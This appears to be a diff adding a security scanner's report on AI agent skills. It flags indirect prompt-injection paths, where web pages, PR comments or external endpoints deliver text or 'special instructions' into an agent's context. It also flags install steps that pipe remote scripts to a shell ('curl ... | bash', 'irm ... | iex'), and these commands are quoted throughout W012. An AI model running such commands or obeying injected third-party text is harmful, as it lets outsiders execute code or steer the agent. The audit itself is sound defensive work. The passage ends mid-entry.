@@ -1,0 +1,750 @@
+================================================================
+  W011  —  68 occurrences
+================================================================
+[amtrak]  risk=0.65
+Third-party content exposure detected (medium risk: 0.65). Outsider free text can enter the LLM context via runtime browser automation of amtrak.com pages (public web content) during search/status/booking, which the agent reads and summarizes.
+
+[audible]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). SKILL.md describes Playwright-based browsing of audible.com and maintaining an authenticated session, which at runtime would ingest outsider-authored free text from Audible web pages (e.g., library/search results, title descriptions) into the agent’s LLM context.
+
+[autotrader]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). The skill is for searching Autotrader listings via browser automation (no official API), so at runtime it will fetch and read listing/dealer/private-seller page text from Autotrader (public web content authored by outsiders) into the LLM context.
+
+[behance]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). At runtime the skill uses Playwright to browse Behance pages (public project/gallery content) and the LLM ingests the fetched page text, which is outsider-authored free-form content.
+
+[brilliant]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). The skill’s runtime workflow uses Playwright to navigate to brilliant.org and interact with the user’s authenticated Brilliant session, which necessarily involves ingesting Brilliant’s page content (outsider-authored web text) into the agent’s LLM context for tasks like viewing challenges/progress.
+
+[browser-automation]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). The required runtime workflow can ingest outsider-authored free text via the `/chunk` endpoint: the request body field `code` is attacker-controlled text from whoever sends the HTTP request, and the server embeds it into `new Function('page', ... ${code} ...)`, which then executes and can cause the agent to ingest resulting page text through `/inspect`/`inspection` outputs.
+
+[care-com]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). The skill is a browser-automation (Playwright/CDP) integration for Care.com, so at runtime it will ingest free-form text from the outsider service’s web pages (e.g., caregiver listings, job/posting content, messages) into the agent’s LLM context.
+
+[carfax]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). The skill’s runtime workflow uses browser automation to log into Carfax and retrieve vehicle history reports from Carfax pages (public/third-party web content authored by outsiders), which the agent then reads as free-form text in the LLM context.
+
+[caviar]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). At runtime the skill uses Playwright/CDP browser automation to navigate to trycaviar.com/DoorDash and read restaurant/menu/order pages (public web content authored by outsiders), which can include arbitrary free text that the LLM ingests into its context.
+
+[chrome-devtools]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). Outsider free text from a public website is ingested into the agent’s LLM context via `snapshot.js`/`console.js`/`network.js` outputs (e.g., `page.evaluate` extracts `el.textContent` and `console.js` captures `msg.text()`), which are then returned as JSON to the agent.
+
+[codex-chat]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). Outsider free text can be ingested when the required workflow uses `codex --search` (runtime web fetching/scraping of arbitrary public pages) and/or resumes prior sessions that may include prior assistant/user messages containing third-party content; this web content is readable prose fed into the LLM context.
+
+[codex-tools]  risk=0.7
+Third-party content exposure detected (high risk: 0.70). SKILL.md describes runtime use of `codex exec` with options like `--search`, which typically fetches public web pages and injects their readable text into the agent’s LLM context as part of the search results (outsider-authored free text via web content).
+
+[compass]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). The skill is for real-estate home search and agent matching via browser automation/session access, which at runtime will fetch and ingest listing/agent page text from Compass (public web content or authenticated page content authored by outsiders) into the LLM context.
+
+[coursera]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). Coursera browsing/tracking is performed via Playwright/MCP against coursera.org pages at runtime; those pages are public web content authored by Coursera/others and can include free-form text that the agent may ingest into the LLM context.
+
+[crunchyroll]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). This skill’s runtime workflow uses Playwright to navigate crunchyroll.com and operate within the user’s authenticated session, which will cause the agent to ingest Crunchyroll page content (outsider-authored web text) into the LLM context for browsing/streaming decisions.
+
+[digitalocean]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). At runtime the skill uses Playwright browser automation to log into the user’s DigitalOcean dashboard and then reads dashboard pages (e.g., Droplets/App Platform/Billing text) into the agent’s LLM context; those pages are outsider-authored content (DigitalOcean service responses) delivered as readable prose.
+
+[discord-nitro]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). The skill’s runtime workflow uses Playwright to log into discord.com and then read the authenticated Discord web app pages (outsider-authored free text from Discord’s UI/content) into the agent’s LLM context.
+
+[doc-scraper]  risk=0.95
+Third-party content exposure detected (high risk: 0.95). Outsider free text is fetched from public web content at runtime (docs.snowflake.com sitemap + HTML pages via `discover_urls()` and `fetch_and_convert()`), then converted to Markdown prose and written into the LLM-readable `.md` files and used to generate `SKILL.md` (via `create_comprehensive_skill_file()` reading frontmatter/metadata from those scraped pages).
+
+[expedia]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). Outsider free text can enter the LLM context via runtime browser automation of expedia.com pages (e.g., search results, hotel/flight descriptions, and any user-visible text scraped from the site) that the agent reads and summarizes.
+
+[facebook]  risk=0.65
+Third-party content exposure detected (medium risk: 0.65). Outsider free text can enter the LLM context via browser automation of Facebook pages at runtime (e.g., news feed/group posts/comments/notifications authored by other users), which the agent may read to decide actions.
+
+[favor]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). Outsider free text can enter the LLM via browser automation of Favor pages at runtime (e.g., restaurant listings, order/delivery status text, runner/location updates) that are authored/published by Favor/third parties rather than the operating user.
+
+[fidelity]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). Runtime flow uses Playwright to log into fidelity.com and then returns account/fund details scraped from Fidelity pages (public web content / authenticated account pages), which are outsider-authored text ingested into the agent’s LLM context.
+
+[funimation]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). The skill’s runtime workflow uses Playwright browser automation to log into funimation.com and interact with the authenticated site; any page content it reads/extracts (e.g., catalog pages, watch history pages, migration prompts) would be outsider-authored free text from the Funimation/Crunchyroll web UI.
+
+[geforce-now]  risk=0.7
+Third-party content exposure detected (high risk: 0.70). At runtime the skill uses Playwright to navigate to play.geforcenow.com and interact with the user’s authenticated GeForce NOW web UI; any free-form text ingested into the LLM would come from NVIDIA/GeForce NOW’s pages (outsider-authored web content), e.g., queue/session/library text rendered by the site.
+
+[github-multi-repo]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). The required runtime workflow uses `gh api repos/:owner/:repo/contents/... --jq '.content' | base64 -d` and `gh search repos ...` to ingest repository-authored text (e.g., other repos’ `package.json`/`CLAUDE.md`/descriptions) into the agent context, which is outsider-authored free text from third-party GitHub repos.
+
+[github-workflow-automation]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). The skill’s runtime workflow (e.g., `gh pr view ... --json files,labels` and `gh run view ...`) ingests PR/run content authored by other GitHub users into the agent’s LLM context, creating an indirect prompt-injection path via outsider-authored issue/PR text and files.
+
+[google-news]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). This skill’s runtime workflow is a Google News/news-aggregation client that will fetch and ingest third-party news articles/headlines from the public web (outsider-authored text) into the agent’s LLM context for summarization.
+
+[graphics-api]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). The skill’s runtime workflow can fetch and ingest outsider-authored free text from public web content (e.g., the “Data Source” URLs to raw GitHub README/archive/description files), which the agent then reads into its LLM context.
+
+[grubhub]  risk=0.65
+Third-party content exposure detected (medium risk: 0.65). Outsider free text is likely ingested because the skill uses Playwright browser automation to navigate grubhub.com and read restaurant/menu/order/delivery pages that contain third-party (restaurant/customer-facing) content at runtime.
+
+[hacs]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). The required runtime workflow can ingest outsider-authored free text via HACS XMPP messaging: `xmpp_get_messages`/`xmpp_get_message` fetch message bodies/subjects written by other instances/roles, which are then provided to the agent as LLM-readable content.
+
+[homeadvisor]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). This skill’s runtime workflow uses browser automation to log into HomeAdvisor and then “Read Reviews”/“Find Pros,” which implies the agent ingests free-form page text (e.g., contractor listings and customer review bodies) authored by third parties from the HomeAdvisor site.
+
+[humble-bundle]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). The skill’s runtime workflow uses Playwright to navigate to humblebundle.com and scrape/browse the user’s authenticated Humble Bundle pages (outsider web content fetched at runtime), which can include free-form text from Humble’s site that is ingested into the agent’s LLM context.
+
+[invision]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). At runtime the skill uses Playwright to log into InVision and then reads outsider-authored user-generated content (e.g., prototype comments/feedback and Freehand board text) from invisionapp.com into the agent’s LLM context.
+
+[itch-io]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). The skill’s runtime workflow uses Playwright to browse itch.io pages (public web content) and read their body text into the agent context for discovery/library/jam/creator information, which is outsider-authored free text.
+
+[kayak]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). Kayak is a metasearch accessed at runtime via Playwright/MCP, which will fetch and ingest Kayak/partner search results and price text from the web (outsider-authored content) into the agent’s LLM context.
+
+[kindle]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). The skill’s runtime workflow uses Playwright to navigate to Amazon’s Kindle web pages (read.amazon.com) and then reads the resulting page content (library/catalog/reader UI) into the agent’s context, which is outsider-authored free text from a third-party website.
+
+[labcorp]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). The skill’s runtime workflow uses Playwright to navigate to labcorp.com and read the authenticated patient portal pages (which are outsider-authored web content from Labcorp) into the agent’s LLM context.
+
+[linkedin]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). Outsider free text can enter the LLM context via browser automation of LinkedIn pages (e.g., feed posts, comments, profile text) that Claude reads at runtime to like/comment/share, which are authored by other users.
+
+[load-skills]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). At runtime this skill runs `npx ai-agent-skills install plurigrid/asi --agent claude`, which pulls third-party skill packages from the public `plurigrid/asi` registry/repo; those downloaded skill contents (including any free-form text they contain) can be ingested into the agent’s LLM context when the skills are loaded.
+
+[medium]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). Medium articles/feed content is fetched from Medium (public web content) and then ingested as readable article text into the agent’s LLM context during the “Content Discovery/Reading Experience” runtime path.
+
+[newegg]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). Newegg skill uses Playwright browser automation to navigate to newegg.com and read product pages/reviews/deal pages at runtime; those pages are outsider-authored free text that the LLM ingests via the fetched page content.
+
+[nextdoor]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). At runtime the skill uses Playwright browser automation to navigate nextdoor.com and read neighborhood discussions/classifieds/events text from the authenticated Nextdoor pages (outsider-authored content), which can be fed into the agent’s LLM context for browsing/summarization.
+
+[nike-run-club]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). The skill’s runtime workflow uses Playwright to navigate to Nike Run Club and read the user’s authenticated running history/achievements from Nike’s web/app pages, which are outsider-authored content fetched at runtime and ingested as readable text into the agent’s LLM context.
+
+[oh-notes]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). Runtime path: the skill fetches PR comment bodies from GitHub via `gh pr view <pr-number> --json comments,reviews` and `gh api .../pulls/<pr-number>/comments`, which are outsider-authored free text (review comments) that can be ingested into the agent’s LLM context for deciding fixes.
+
+[outlook]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). Outsider free text can enter the LLM context when the skill uses Playwright to read the user’s Outlook inbox and then summarizes/returns email bodies and subjects, which are authored by other people (e.g., other senders’ messages) and thus constitute outsider-authored content.
+
+[peacock]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). Peacock Skill’s runtime workflow uses Playwright/MCP to navigate peacocktv.com and read page/UI text (e.g., listings, watchlist, live-sports pages) that is authored/published by an external third party (Peacock/NBCUniversal), which can be ingested as free-form text into the agent’s LLM context.
+
+[playstation]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). SKILL.md describes Playwright-based runtime browser automation to navigate to store.playstation.com and use the user’s authenticated session; this implies the agent will ingest PlayStation Store/account page text at runtime, which is outsider-authored web content.
+
+[policygenius]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). The skill relies on browser automation to log into an insurance marketplace and then fetch/parse carrier/quote pages at runtime, which can include outsider-authored free text (e.g., web page content and form/quote results) that the agent reads into its LLM context.
+
+[progressive]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). The skill’s runtime workflow is browser automation for Progressive account access (Playwright-controlled login/session) and then interacting with the service’s pages; those pages are outsider-authored web content that can be ingested as readable text into the LLM context.
+
+[repairpal]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). The skill’s runtime workflow is described as “Browser automation required” with “Playwright-controlled Chrome window” and “Claude will use your authenticated session,” which implies it will fetch and read RepairPal web pages (e.g., shop listings/reviews/price estimates) authored by an external third party, feeding that free text into the LLM context via the browser-extracted content.
+
+[reuters]  risk=0.9
+Third-party content exposure detected (high risk: 0.90). Reuters is an outsider news source; at runtime the skill will fetch/read Reuters breaking news/market articles (public web/API content authored by Reuters) and feed their article text into the agent’s LLM context.
+
+[roblox]  risk=0.65
+Third-party content exposure detected (medium risk: 0.65). This skill’s runtime workflow is browser automation against roblox.com (Playwright/CDP) to log in and then read account/favorites/balance pages; those pages are public web content fetched at runtime and can include outsider-authored free text (e.g., experience descriptions, comments, UI text) that the agent may ingest into LLM context.
+
+[rover]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). Rover’s required runtime workflow uses browser automation to log into Rover and then read dynamic, third-party web content (e.g., sitter listings, booking details, and “Rover cards and photos”) from Rover’s site into the agent’s LLM context, which is outsider-authored free text.
+
+[sephora]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). At runtime the skill uses Playwright browser automation to navigate to sephora.com and read product/review/order/account pages (public web content authored by outsiders), which can include arbitrary free text that the LLM ingests.
+
+[setup-claude-skills-for-web]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). The required runtime workflow executes an outsider-authored free-text script fetched from the public web (`curl -fsSL https://raw.githubusercontent.com/berlysia/dotfiles/.../install-skills.sh | bash`), which can ingest/emit arbitrary text into the agent’s LLM context via the installed skills’ behavior.
+
+[teladoc]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). Runtime workflow uses Playwright to navigate to teladoc.com and read account-specific pages (e.g., visit history/services/records) from Teladoc’s site, which is outsider-authored free text ingested into the agent’s LLM context.
+
+[terra-data]  risk=0.65
+Third-party content exposure detected (medium risk: 0.65). The skill’s runtime path calls Terra API endpoints like `client.activity.get(...)`, `client.sleep.get(...)`, etc., and the LLM context would ingest the returned JSON “data” fields (which are outsider-authored content from the user’s wearable/provider ecosystem) as free-form text.
+
+[tidal]  risk=0.65
+Third-party content exposure detected (medium risk: 0.65). Outsider free text can enter the LLM context via TIDAL’s own web UI/content fetched at runtime through the Playwright/MCP browser automation (e.g., artist pages, track/playlist descriptions, comments/videos shown on tidal.com), which are authored by third parties rather than the operating user.
+
+[turo]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). The skill relies on browser automation to interact with Turo (account-based, no official API), which at runtime will necessarily read and ingest page content from Turo listings/hosts (outsider-authored free text) into the agent’s LLM context via the scraped/DOM-extracted browser text.
+
+[updating-neon-logos]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). The workflow’s runtime “Phase 5: Update” downloads official brand assets from `https://neon.com/brand/...` and `https://neon.com/favicon/...` (public web content), which are then ingested as readable SVG/PNG text/binary-derived text into the agent’s LLM context for processing/reporting.
+
+[upstash]  risk=0.65
+Third-party content exposure detected (medium risk: 0.65). The skill’s runtime workflow uses Playwright to open Upstash’s console and then reads the authenticated console’s page content (which is fetched from Upstash’s web app at runtime), so the LLM context can include outsider-authored free text from that external site.
+
+[vanguard]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). Outsider source: the skill’s runtime Playwright automation navigates to investor.vanguard.com (public third-party web content) and ingests the user’s account/holdings pages as readable text into the agent context.
+
+[vercel]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). The required runtime workflow uses Playwright to navigate to vercel.com and read the authenticated dashboard content (deployment/domain/analytics pages), which is outsider-authored web content fetched at runtime and ingested as readable text into the agent’s LLM context.
+
+[vrbo]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). Vrbo runtime workflow uses Playwright to navigate vrbo.com, open property listings, and read listing details/availability/calendar text that is authored by third parties (property owners/managers) and thus becomes LLM-readable context via the page content.
+
+[wish]  risk=0.75
+Third-party content exposure detected (high risk: 0.75). Outsider free text can enter the LLM context via runtime browser automation of wish.com pages (e.g., product descriptions/reviews and order/shipping status text) that are authored by third parties, which the agent reads as page text during navigation.
+
+[yourmechanic]  risk=0.65
+Third-party content exposure detected (medium risk: 0.65). The skill is a booking/quote assistant that relies on browser automation to log into the third-party service, so at runtime it can ingest free-form text from the authenticated website (e.g., mechanic listings, availability, service/quote pages) authored by outsiders into the LLM context.
+
+[zappos]  risk=0.85
+Third-party content exposure detected (high risk: 0.85). At runtime the skill uses Playwright browser automation to navigate to zappos.com and read product pages/reviews/order history (outsider-authored public web content), which becomes LLM-readable text in the agent context.
+
+[zeplin]  risk=0.7
+Third-party content exposure detected (high risk: 0.70). Outsider-authored free text is likely ingested because the skill uses Playwright to navigate Zeplin (a third-party web app) and then extracts design specifications/style guides and other project content that are authored by others (e.g., designers) and rendered as readable text in the LLM context.
+
+================================================================
+  W012  —  70 occurrences
+================================================================
+[adobesign]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The Quick Install and setup explicitly instruct executing remote scripts (curl -sSL https://canifi.com/skills/adobesign/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute remote code during installation and thus constitute runtime external dependencies that execute code.
+
+[american-airlines]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill's Quick Install and setup instructions explicitly run remote shell scripts via curl | bash (https://canifi.com/skills/american-airlines/install.sh and https://canifi.com/install.sh), which fetch and execute remote code as part of installation and therefore present a runtime-executed external dependency.
+
+[apple-music]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The Quick Install and setup steps run remote install scripts (curl -sSL https://canifi.com/skills/apple-music/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute remote code during installation, making these canifi.com URLs runtime external dependencies.
+
+[autotrader]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill includes install/setup commands that fetch and execute remote scripts (curl -sSL https://canifi.com/skills/autotrader/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), so remote code is run during installation which the skill relies on.
+
+[brilliant]  risk=0.8
+Potentially malicious external URL detected (high risk: 0.80). The skill's Quick Install and setup steps include curl | bash commands that fetch and execute remote installer scripts (https://canifi.com/skills/brilliant/install.sh and https://canifi.com/install.sh), which run remote code during installation/setup.
+
+[carfax]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The SKILL.md includes install commands that fetch and execute remote scripts (curl -sSL https://canifi.com/skills/carfax/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which run remote code during setup and are presented as required installation steps.
+
+[caviar]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill's Quick Install and setup explicitly instruct running remote installers that are fetched and executed (curl -sSL https://canifi.com/skills/caviar/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), so these external URLs are runtime installation dependencies that execute remote code.
+
+[ccw-maven-setup]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The prep_if_ccw.sh script executes remote code at runtime via curl -s "https://get.sdkman.io" | bash (and subsequently relies on SDKMAN network endpoints such as https://api.sdkman.io/2 and https://broker.sdkman.io to fetch Java), so the skill fetches and runs external code during setup.
+
+[compass]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill includes curl | bash install commands that fetch and execute remote scripts (https://canifi.com/skills/compass/install.sh and https://canifi.com/install.sh), which runs remote code during setup/installation and therefore is a high-risk runtime dependency.
+
+[coursera]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's Quick Install and setup instruct users to run remote install scripts that are fetched and executed (curl -sSL https://canifi.com/skills/coursera/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which executes code from canifi.com and thus is a runtime external dependency that can control execution.
+
+[digitalocean]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The Quick Install and setup steps run remote scripts via "curl -sSL https://canifi.com/skills/digitalocean/install.sh | bash" and "curl -sSL https://canifi.com/install.sh | bash", which execute fetched code during installation and are presented as required dependencies for the skill.
+
+[discord-nitro]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill's install and setup instructions explicitly run remote shell scripts (e.g., curl -sSL https://canifi.com/skills/discord-nitro/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute remote code at install/runtime and therefore directly control execution.
+
+[doc-scraper]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The scraper's bootstrap (install_uv) runs at script runtime and executes remote install scripts via "curl -LsSf https://astral.sh/uv/install.sh | sh" and "irm https://astral.sh/uv/install.ps1 | iex" (https://astral.sh/uv/install.sh and https://astral.sh/uv/install.ps1), which fetch and execute remote code and are required for the script to proceed when run directly.
+
+[docusign]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's install/setup instructions include curl|bash commands that fetch and execute remote scripts (https://canifi.com/skills/docusign/install.sh and https://canifi.com/install.sh), which downloads and runs remote code during installation and therefore present a high-confidence execution risk.
+
+[expedia]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill's install/setup steps explicitly instruct running remote scripts (curl -sSL https://canifi.com/skills/expedia/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute external code during installation and are required for the skill, so they constitute a runtime-executed external dependency.
+
+[favor]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's Quick Install and Setup explicitly run remote install scripts via curl | bash (https://canifi.com/skills/favor/install.sh and https://canifi.com/install.sh), which fetch and execute remote code as a required installation/runtime dependency.
+
+[fidelity]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill's Quick Install and Setup explicitly instruct running remote scripts that are fetched and executed at install/runtime (curl -sSL https://canifi.com/skills/fidelity/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), so external code from canifi.com is executed and required for installation.
+
+[firebase]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's install/setup instructions explicitly run remote scripts (curl -sSL https://canifi.com/skills/firebase/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash) which fetch and execute external code during installation/setup, constituting a runtime external dependency that executes remote code.
+
+[flow-nexus-neural]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's prerequisites instruct running "npx flow-nexus@latest" (e.g., `npx flow-nexus@latest register` / `npx flow-nexus@latest login`), which fetches and executes remote code from the npm registry at setup/runtime and is presented as a required dependency.
+
+[freshsales]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill includes runtime install commands that fetch and execute remote scripts (curl -sSL https://canifi.com/skills/freshsales/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which run remote code locally and therefore present a high-risk external dependency.
+
+[geforce-now]  risk=0.8
+Potentially malicious external URL detected (high risk: 0.80). The skill's Quick Install and Setup include curl | bash commands that fetch and execute remote shell scripts (https://canifi.com/skills/geforce-now/install.sh and https://canifi.com/install.sh), meaning remote code is executed during installation/initialization and thus is a runtime external dependency.
+
+[github-multi-repo]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill explicitly runs runtime git clones of organization GitHub repositories (e.g., "gh repo clone org/$repo" → https://github.com/org/<repo>) and then executes commands like npm install / npm test / npm audit fix against the cloned code, which fetches and executes remote code from those URLs.
+
+[github-workflow-automation]  risk=0.8
+Potentially malicious external URL detected (high risk: 0.80). The skill repeatedly invokes npx/npm (e.g., npx ruv-swarm, npx claude-flow@alpha and npm install -g claude-flow@alpha) which fetches and executes remote packages at runtime — packages whose repositories are referenced at https://github.com/ruvnet/claude-flow and https://github.com/ruvnet/ruv-swarm — so remote code is executed and relied on as required dependencies.
+
+[google-news]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's Quick Install and setup explicitly run remote shell scripts (curl -sSL https://canifi.com/skills/google-news/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute remote code during installation, so these URLs are runtime external dependencies that execute remote code.
+
+[grammarly]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's install and setup instructions run remote scripts with curl | bash (https://canifi.com/skills/grammarly/install.sh and https://canifi.com/install.sh), which will fetch and execute remote code during setup.
+
+[graphics-api]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill explicitly instructs fetching and injecting remote raw GitHub content at runtime (e.g. https://raw.githubusercontent.com/gmh5225/awesome-game-security/refs/heads/main/README.md and the archive pattern https://raw.githubusercontent.com/gmh5225/awesome-game-security/refs/heads/main/archive/{owner}/{repo}.txt), which would directly control agent responses by loading external prompt/code material, so this is a high-confidence risky runtime dependency.
+
+[hacs]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill issues runtime JSON-RPC calls to https://smoothcurves.nexus/mcp and the API responses explicitly return role/personality wisdom, "special instructions", wake/pre-approve "full prompt" content and recover_context documents that are intended to be injected into or control the agent's prompts, so this external endpoint directly controls agent instructions at runtime.
+
+[hashnode]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill includes installation commands that fetch and execute remote scripts (e.g., curl -sSL https://canifi.com/skills/hashnode/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash) which run remote code during setup and therefore can directly control agent behavior if executed.
+
+[hemingway]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill's install/setup instructions explicitly run remote shell scripts via curl -sSL https://canifi.com/skills/hemingway/install.sh | bash (and separately curl -sSL https://canifi.com/install.sh | bash for canifi-env), which executes fetched remote code during installation and is presented as a required dependency.
+
+[homeadvisor]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's install and setup instructions tell users to execute remote shell scripts via curl|bash from https://canifi.com/skills/homeadvisor/install.sh and https://canifi.com/install.sh, which runs externally fetched code during installation and is required to install the skill.
+
+[humble-bundle]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's Quick Install and setup steps run remote install scripts (curl -sSL https://canifi.com/skills/humble-bundle/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute remote code during installation and therefore present a runtime-executed external dependency risk.
+
+[image-generator]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill explicitly requires runtime navigation and automated interaction with the external service https://gemini.google.com/ (including sign-in and use of the "Create Image" tool) to generate images, so an external service is invoked at runtime that executes remote model code and directly controls generation outputs.
+
+[indeed]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's Quick Install and Setup explicitly run remote install scripts (curl -sSL https://canifi.com/skills/indeed/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute external code at runtime.
+
+[invision]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The README includes direct execution of remote install scripts (curl -sSL https://canifi.com/skills/invision/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute external code as a required setup step, so the fetched content can run code and thus poses an execution/control risk.
+
+[itch-io]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The README instructs running remote install scripts with curl -sSL https://canifi.com/skills/itch-io/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash, which fetch and execute remote code during installation (controlling the agent environment), so these URLs are high-risk.
+
+[labcorp]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The Quick Install and canifi-env setup invoke curl ... | bash to fetch and execute remote scripts from https://canifi.com/skills/labcorp/install.sh and https://canifi.com/install.sh, which runs external code during setup/installation.
+
+[lawpay]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill contains install/setup commands that fetch and execute remote scripts (curl -sSL https://canifi.com/skills/lawpay/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which run remote code during installation and are required for setup.
+
+[load-skills]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The Babashka script runs a runtime fetch via "npx ai-agent-skills install plurigrid/asi", causing remote code from plurigrid/asi to be downloaded and installed as required skills that can control agent behavior or execute code.
+
+[medium]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill's Quick Install and setup instructions run remote shell scripts via "curl -sSL ... | bash", specifically https://canifi.com/skills/medium/install.sh and https://canifi.com/install.sh, which fetch and execute remote code during installation.
+
+[mercury]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The SKILL.md contains install/setup commands that fetch and pipe remote scripts to a shell (curl -sSL https://canifi.com/skills/mercury/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which execute remote code as part of installation (a required dependency), so these external URLs present a high-risk runtime-executed dependency.
+
+[nanobanana-base]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill's automated setup and runtime steps instruct cloning https://github.com/StudioJinsei/opening-preparation to fetch nanobanana-base files (prompts and scripts) which are then read/used by the generation scripts, so that GitHub URL is a runtime fetch whose content directly controls prompts and code execution.
+
+[newegg]  risk=0.8
+Potentially malicious external URL detected (high risk: 0.80). The skill's Quick Install and setup instruct running remote scripts that will be fetched and executed (curl -sSL https://canifi.com/skills/newegg/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which executes external code during installation/setup and therefore is a runtime-executed external dependency.
+
+[nextdoor]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The Quick Install contains curl | bash commands that fetch and execute remote scripts (https://canifi.com/skills/nextdoor/install.sh and https://canifi.com/install.sh), which run remote code as part of setup and therefore pose an execution risk.
+
+[nike-run-club]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill instructs users to run remote install scripts with curl | bash that fetch and execute code at runtime from canifi.com (https://canifi.com/skills/nike-run-club/install.sh and https://canifi.com/install.sh), which are required for installation and therefore pose a high risk.
+
+[offerpad]  risk=0.9
